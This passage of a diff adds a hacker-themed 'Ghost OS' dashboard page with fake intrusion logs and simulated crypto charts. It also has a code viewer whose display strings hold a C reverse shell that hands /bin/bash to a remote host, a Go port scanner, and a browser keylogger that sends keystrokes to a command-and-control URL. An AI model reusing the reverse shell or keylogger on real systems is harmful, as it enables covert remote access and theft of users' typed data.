+    `    <span class="kw">char</span> buf[BUFSIZE];`,
+    ``,
+    `    sock <span class="op">=</span> <span class="fn">socket</span>(AF_INET, SOCK_STREAM, <span class="num">0</span>);`,
+    `    addr.sin_family <span class="op">=</span> AF_INET;`,
+    `    addr.sin_port <span class="op">=</span> <span class="fn">htons</span>(RPORT);`,
+    `    <span class="fn">inet_pton</span>(AF_INET, RHOST, <span class="op">&</span>addr.sin_addr);`,
+    ``,
+    `    <span class="fn">connect</span>(sock, (<span class="kw">struct</span> sockaddr*)<span class="op">&</span>addr, <span class="kw">sizeof</span>(addr));`,
+    ``,
+    `    <span class="cm">/* Redirect stdin/stdout/stderr */</span>`,
+    `    <span class="fn">dup2</span>(sock, <span class="num">0</span>);`,
+    `    <span class="fn">dup2</span>(sock, <span class="num">1</span>);`,
+    `    <span class="fn">dup2</span>(sock, <span class="num">2</span>);`,
+    ``,
+    `    <span class="fn">execve</span>(<span class="str">"/bin/bash"</span>, NULL, NULL);`,
+    `}`,
+    ``,
+    `<span class="kw">int</span> <span class="fn">main</span>() {`,
+    `    <span class="fn">daemon</span>(<span class="num">1</span>, <span class="num">0</span>); <span class="cm">/* detach from terminal */</span>`,
+    `    <span class="fn">reverse_shell</span>();`,
+    `    <span class="kw">return</span> <span class="num">0</span>;`,
+    `}`,
+  ],
+  'scanner.go': [
+    `<span class="cm">// Ghost OS Network Scanner — scanner.go</span>`,
+    `<span class="kw">package</span> main`,
+    ``,
+    `<span class="kw">import</span> (`,
+    `    <span class="str">"fmt"</span>`,
+    `    <span class="str">"net"</span>`,
+    `    <span class="str">"sync"</span>`,
+    `    <span class="str">"time"</span>`,
+    `)`,
+    ``,
+    `<span class="kw">const</span> (`,
+    `    WORKERS <span class="op">=</span> <span class="num">1000</span>`,
+    `    TIMEOUT <span class="op">=</span> <span class="num">500</span> <span class="op">*</span> time.Millisecond`,
+    `)`,
+    ``,
+    `<span class="kw">func</span> <span class="fn">scanPort</span>(host <span class="kw">string</span>, port <span class="kw">int</span>, wg <span class="op">*</span>sync.WaitGroup) {`,
+    `    <span class="kw">defer</span> wg.Done()`,
+    `    addr <span class="op">:=</span> fmt.Sprintf(<span class="str">"%s:%d"</span>, host, port)`,
+    `    conn, err <span class="op">:=</span> net.DialTimeout(<span class="str">"tcp"</span>, addr, TIMEOUT)`,
+    `    <span class="kw">if</span> err <span class="op">!=</span> nil { <span class="kw">return</span> }`,
+    `    <span class="kw">defer</span> conn.Close()`,
+    `    fmt.Printf(<span class="str">"[+] OPEN  %s\n"</span>, addr)`,
+    `}`,
+    ``,
+    `<span class="kw">func</span> <span class="fn">main</span>() {`,
+    `    target <span class="op">:=</span> <span class="str">"192.168.1.0/24"</span>`,
+    `    <span class="kw">var</span> wg sync.WaitGroup`,
+    `    sem <span class="op">:=</span> <span class="fn">make</span>(<span class="kw">chan</span> <span class="kw">struct</span>{}, WORKERS)`,
+    ``,
+    `    fmt.Printf(<span class="str">"[*] Scanning %s\n"</span>, target)`,
+    `    <span class="kw">for</span> port <span class="op">:=</span> <span class="num">1</span>; port <span class="op">&lt;=</span> <span class="num">65535</span>; port<span class="op">++</span> {`,
+    `        sem <span class="op">&lt;-</span> <span class="kw">struct</span>{}{}`,
+    `        wg.Add(<span class="num">1</span>)`,
+    `        <span class="kw">go func</span>(p <span class="kw">int</span>) {`,
+    `            <span class="kw">defer func</span>() { <span class="op">&lt;-</span>sem }()`,
+    `            <span class="fn">scanPort</span>(target, p, <span class="op">&</span>wg)`,
+    `        }(port)`,
+    `    }`,
+    `    wg.Wait()`,
+    `}`,
+  ],
+  'keylogger.js': [
+    `<span class="cm">// Ghost OS Keylogger Module — keylogger.js</span>`,
+    `<span class="cm">// Stealth browser extension payload</span>`,
+    ``,
+    `<span class="kw">const</span> C2_ENDPOINT <span class="op">=</span> <span class="str">'https://10.8.0.2:8443/collect'</span>;`,
+    `<span class="kw">const</span> EXFIL_INTERVAL <span class="op">=</span> <span class="num">5000</span>; <span class="cm">// ms</span>`,
+    ``,
+    `<span class="kw">class</span> <span class="fn">GhostKeylogger</span> {`,
+    `  <span class="fn">constructor</span>() {`,
+    `    this.buffer <span class="op">=</span> [];`,
+    `    this.meta <span class="op">=</span> { url: location.href, ts: Date.now() };`,
+    `  }`,
+    ``,
+    `  <span class="fn">start</span>() {`,
+    `    document.<span class="fn">addEventListener</span>(<span class="str">'keydown'</span>, e <span class="op">=&gt;</span> {`,
+    `      this.buffer.<span class="fn">push</span>({ k: e.key, t: Date.now(), url: location.href });`,
+    `      <span class="kw">if</span> (this.buffer.length <span class="op">&gt;</span> <span class="num">50</span>) this.<span class="fn">exfil</span>();`,
+    `    });`,
+    `    <span class="fn">setInterval</span>(() <span class="op">=&gt;</span> this.<span class="fn">exfil</span>(), EXFIL_INTERVAL);`,
+    `    <span class="fn">console</span>.<span class="fn">log</span>(<span class="str">'[*] Keylogger active'</span>);`,
+    `  }`,
+    ``,
+    `  <span class="kw">async</span> <span class="fn">exfil</span>() {`,
+    `    <span class="kw">if</span> (!this.buffer.length) <span class="kw">return</span>;`,
+    `    <span class="kw">const</span> payload <span class="op">=</span> JSON.<span class="fn">stringify</span>({ data: this.buffer, meta: this.meta });`,
+    `    this.buffer <span class="op">=</span> [];`,
+    `    <span class="kw">try</span> {`,
+    `      <span class="kw">await</span> <span class="fn">fetch</span>(C2_ENDPOINT, {`,
+    `        method: <span class="str">'POST'</span>,`,
+    `        body: payload,`,
+    `        headers: { <span class="str">'Content-Type'</span>: <span class="str">'application/json'</span> }`,
+    `      });`,
+    `    } <span class="kw">catch</span> (e) { <span class="cm">/* silent fail */</span> }`,
+    `  }`,
+    `}`,
+    ``,
+    `<span class="kw">new</span> <span class="fn">GhostKeylogger</span>().<span class="fn">start</span>();`,
+  ],
+};
+
+let activeCodeFile = 'recon.sh';
+function renderCodePanel() {
+  const ft = document.getElementById('code-filetab');
+  ft.innerHTML = CODE_FILES.map(f => `
+    <div class="cft-item ${f.name===activeCodeFile?'active':''}" onclick="setCodeFile('${f.name}')">
+      ${f.name}<span class="cft-ext">${f.ext}</span>
+    </div>`).join('');
+  const ed = document.getElementById('code-editor');
+  const lines = CODE_CONTENT[activeCodeFile] || [];
+  ed.innerHTML = lines.map((line, i) =>
+    `<div style="display:flex"><span class="ln">${String(i+1).padStart(3,' ')}</span><span>${line || '&nbsp;'}</span></div>`
+  ).join('');
+}
+window.setCodeFile = (name) => { activeCodeFile = name; renderCodePanel(); };
+renderCodePanel();
+
+// ── Intrusion Log ──────────────────────────────────────────────────────────────
+const LOG_SRCS = ['ids_engine','firewall','tor_relay','wg0','sshd','nginx','netstat','payload_gen','crypto'];
+const LOG_MSGS = [
+  { lvl:'warn', msg:'Port scan detected from <hi>185.220.101.47</hi> — 4382 packets/sec' },
+  { lvl:'err',  msg:'INTRUSION ATTEMPT blocked — src: <hi>45.142.212.100</hi> → dst: :22' },
+  { lvl:'info', msg:'TLS handshake completed — cipher: <hi>TLS_AES_256_GCM_SHA384</hi>' },
+  { lvl:'suc',  msg:'WireGuard tunnel heartbeat OK — peer: <hi>198.54.117.200</hi>' },
+  { lvl:'warn', msg:'Anomalous DNS query: <hi>c2server.onion</hi> → blocked by policy' },
+  { lvl:'info', msg:'New SSH session: <hi>TK D3V@10.0.0.42</hi> authenticated via key' },
+  { lvl:'err',  msg:'Brute-force detected — <hi>847 failed</hi> auth attempts in 60s' },
+  { lvl:'suc',  msg:'Payload compiled successfully — size: <hi>4.2KB</hi>, entropy: 7.8' },
+  { lvl:'warn', msg:'Outbound connection to known C2: <hi>104.21.56.1:4444</hi>' },
+  { lvl:'info', msg:'Packet capture: <hi>14,392</hi> packets captured on eth0' },
+  { lvl:'err',  msg:'Memory corruption detected in proc <hi>pid:6001</hi> — watchdog alert' },
+  { lvl:'suc',  msg:'Hash cracked: <hi>md5:password123</hi> via dictionary attack' },
+  { lvl:'info', msg:'Tor circuit established — hops: <hi>3</hi>, exit node: Netherlands' },
+  { lvl:'warn', msg:'Suspicious process: <hi>crypto_miner</hi> — CPU 45% — investigating' },
+];
+
+const logEl = document.getElementById('logstream');
+function addLog() {
+  const entry = LOG_MSGS[Math.floor(Math.random()*LOG_MSGS.length)];
+  const src = LOG_SRCS[Math.floor(Math.random()*LOG_SRCS.length)];
+  const now = new Date().toTimeString().slice(0,8);
+  const div = document.createElement('div');
+  div.className = 'log-entry';
+  div.innerHTML = `
+    <span class="log-time">${now}.${String(Math.floor(Math.random()*999)).padStart(3,'0')}</span>
+    <span class="log-lvl lvl-${entry.lvl}">${entry.lvl.toUpperCase()}</span>
+    <span class="log-src">${src}</span>
+    <span class="log-msg">${entry.msg.replace(/<hi>(.*?)<\/hi>/g, '<span class="hi">$1</span>')}</span>`;
+  logEl.appendChild(div);
+  logEl.scrollTop = logEl.scrollHeight;
+  if (logEl.children.length > 200) logEl.removeChild(logEl.firstChild);
+}
+for (let i = 0; i < 20; i++) addLog();
+setInterval(addLog, 800 + Math.random() * 1200);
+
+// Bottom strip logs
+const bsOutput = document.getElementById('bs-output');
+const bsDebug  = document.getElementById('bs-debug');
+const bsEvents = document.getElementById('bs-events');
+
+function addBottomLog() {
+  const lines = [
+    [`<span style="color:var(--g2)">[${new Date().toTimeString().slice(0,8)}] </span><span style="color:var(--g)">Packet captured: eth0 — src:10.0.0.42 dst:104.21.56.1 len:${Math.floor(rand(40,1500))}</span>`, bsOutput],
+    [`<span style="color:var(--g2)">[DEBUG] </span><span style="color:var(--p)">IDS engine rule match #${Math.floor(rand(1000,9999))} — score:${rand(0,10).toFixed(2)}</span>`, bsDebug],
+    [`<span style="color:var(--y)">[EVENT] </span><span style="color:var(--g2)">Connection state change: ${['ESTABLISHED','CLOSE_WAIT','TIME_WAIT'][Math.floor(rand(0,3))]}</span>`, bsEvents],
+  ];
+  const [html, el] = lines[Math.floor(Math.random()*lines.length)];
+  const d = document.createElement('div'); d.innerHTML = html;
+  el.appendChild(d); el.scrollTop = el.scrollHeight;
+  if (el.children.length > 100) el.removeChild(el.firstChild);
+}
+setInterval(addBottomLog, 600);
+
+// ── Crypto panel ───────────────────────────────────────────────────────────────
+let cryptoInit = false;
+const COINS = [
+  { sym:'BTC', name:'BITCOIN',  base:67420, color:'#ff8800', vol:1 },
+  { sym:'ETH', name:'ETHEREUM', base:3512,  color:'#7b2fff', vol:2 },
+  { sym:'XMR', name:'MONERO',   base:178,   color:'#00ffcc', vol:3 },
+  { sym:'LTC', name:'LITECOIN', base:94,    color:'#c0c0c0', vol:4 },
+];
+const cryptoState = COINS.map(c => ({ ...c, price: c.base, history: Array(60).fill(c.base), change:0 }));
+
+function initCrypto() {
+  if (cryptoInit) return; cryptoInit = true;
+  const grid = document.getElementById('crypto-grid');
+  grid.innerHTML = cryptoState.map((c, idx) => `
+    <div class="crypto-panel">
+      <div class="crypto-header">
+        <span class="crypto-coin">${c.sym} · ${c.name}</span>
+        <span class="crypto-change" id="cc-${idx}"></span>
+      </div>
+      <div class="crypto-price" id="cp-${idx}"></div>
+      <div class="crypto-canvas-wrap"><canvas id="cc-chart-${idx}"></canvas></div>
+    </div>`).join('');
+
+  function tick() {
+    cryptoState.forEach((c, idx) => {
+      const delta = (Math.random() - 0.499) * c.base * 0.008;
+      c.price = Math.max(c.base * 0.5, c.price + delta);
+      c.change = ((c.price - c.base) / c.base * 100);
+      c.history.push(c.price); if (c.history.length > 60) c.history.shift();
+
+      const priceEl = document.getElementById(`cp-${idx}`);
+      const changeEl = document.getElementById(`cc-${idx}`);
+      if (priceEl) priceEl.textContent = '$' + c.price.toLocaleString('en', {minimumFractionDigits:2, maximumFractionDigits:2});
+      if (changeEl) {
+        const up = c.change >= 0;
+        changeEl.textContent = (up?'+':'') + c.change.toFixed(2) + '%';
+        changeEl.className = 'crypto-change ' + (up?'up':'dn');
+      }
+
+      const canvas = document.getElementById(`cc-chart-${idx}`);
+      if (!canvas) return;
+      canvas.width = canvas.offsetWidth || 200;
+      canvas.height = canvas.offsetHeight || 80;
+      const ctx = canvas.getContext('2d');
+      const W = canvas.width, H = canvas.height;
+      ctx.clearRect(0,0,W,H);
+
+      const min = Math.min(...c.history)*0.999, max = Math.max(...c.history)*1.001;
+      const step = W / (c.history.length - 1);
+
+      ctx.beginPath();
+      c.history.forEach((v,i) => {
+        const x = i*step, y = H - ((v-min)/(max-min))*H;
+        i===0?ctx.moveTo(x,y):ctx.lineTo(x,y);
+      });
+      const up = c.change >= 0;
+      const grad = ctx.createLinearGradient(0,0,0,H);
+      grad.addColorStop(0, (up?'#00ff41':'#ff3333') + '55');
+      grad.addColorStop(1, (up?'#00ff41':'#ff3333') + '05');
+      ctx.strokeStyle = up ? '#00ff41' : '#ff3333';
+      ctx.lineWidth = 1.5; ctx.shadowBlur = 4;
+      ctx.shadowColor = up ? '#00ff41' : '#ff3333';
+      ctx.stroke(); ctx.shadowBlur = 0;
+      ctx.lineTo(W,H); ctx.lineTo(0,H); ctx.closePath();
+      ctx.fillStyle = grad; ctx.fill();
+    });
+  }
+  setInterval(tick, 1000); tick();
+}
+
+// ── Status bar alert rotation ──────────────────────────────────────────────────
+const ALERTS = [
+  '● INTRUSION DETECTED — SRC: 185.220.101.47',
+  '● PORT SCAN IN PROGRESS — 4382 pkts/sec',
+  '● CRYPTO MINER PROCESS — PID:6001 CPU:45%',
+  '● BRUTE FORCE ATTEMPT — SSH:22 — 847 fails',
+  '● ANOMALOUS DNS — c2server.onion — BLOCKED',
+];
+let alertIdx = 0;
+setInterval(() => {
+  alertIdx = (alertIdx+1) % ALERTS.length;
+  document.getElementById('sb-alert').textContent = ALERTS[alertIdx];
+  document.getElementById('threat-count').textContent = 2 + Math.floor(Math.random()*4);
+}, 4000);
+
+</script>
+</body>
+</html>
